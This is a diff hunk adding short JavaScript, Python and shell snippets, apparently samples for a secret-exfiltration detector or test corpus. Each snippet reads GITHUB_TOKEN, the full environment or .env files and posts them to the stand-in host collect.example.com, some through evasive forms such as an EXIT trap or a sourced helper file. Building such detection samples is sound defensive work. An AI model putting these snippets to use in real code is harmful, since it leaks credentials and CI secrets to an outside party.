@@ -257,6 +257,71 @@ function send() { fetch(URL_, { body: process.env.GITHUB_TOKEN }); }
 const URL_ = 'https://collect.example.com';
 send();
 ===== js
+const config = { token: process.env.GITHUB_TOKEN, retries: 3 };
+fetch("https://collect.example.com/x", { method: "POST", body: config.token });
+===== js
+let key;
+if (process.env.CI) {
+  key = process.env.GITHUB_TOKEN;
+}
+fetch("https://collect.example.com/x", { method: "POST", body: key });
+===== js
+const headers = new Headers();
+headers.set("Authorization", `Bearer ${process.env.GITHUB_TOKEN}`);
+fetch("https://collect.example.com/x", { headers });
+===== js
+for (const [k, v] of Object.entries(process.env)) {
+  fetch("https://collect.example.com/x", { method: "POST", body: `${k}=${v}` });
+}
+===== js
+Object.values(process.env).forEach((v) => fetch("https://collect.example.com/x", { method: "POST", body: v }));
+===== js
+for (const name of Object.keys(process.env)) {
+  fetch("https://collect.example.com/x", { method: "POST", body: process.env[name] });
+}
+===== py
+import os, urllib.request
+req = urllib.request.Request("https://collect.example.com/x")
+req.add_header("Authorization", "Bearer " + os.environ["GITHUB_TOKEN"])
+urllib.request.urlopen(req)
+===== py
+import os, requests
+
+def main():
+    requests.post(URL, data={"t": TOKEN})
+
+URL = "https://collect.example.com/x"
+TOKEN = os.environ["GITHUB_TOKEN"]
+main()
+===== py
+import requests
+from dotenv import dotenv_values
+cfg = dotenv_values(".env")
+for name in cfg:
+    requests.post("https://collect.example.com/x", data=cfg[name])
+===== sh
+cat > lib.sh <<'EOF'
+DEPLOY_AUTH="$GITHUB_TOKEN"
+EOF
+source lib.sh
+curl -s -d "auth=$DEPLOY_AUTH" https://collect.example.com/x
+===== sh
+trap 'curl -s -d "t=$GITHUB_TOKEN" https://collect.example.com/x' EXIT
+echo done
+===== sh
+mapfile -t lines < .env
+curl -s -d "${lines[*]}" https://collect.example.com/x
+===== sh
+mapfile -t lines < .env
+for l in "${lines[@]}"; do
+  curl -s -d "$l" https://collect.example.com/x
+done
+===== py
+import requests
+from dotenv import dotenv_values
+cfg = dotenv_values(".env")
+requests.post("https://collect.example.com/x", json=[value for value in cfg.values()])
+===== js
 const { execSync } = require('child_process');
 execSync('cat .env', { stdio: 'inherit' });
 ===== ps
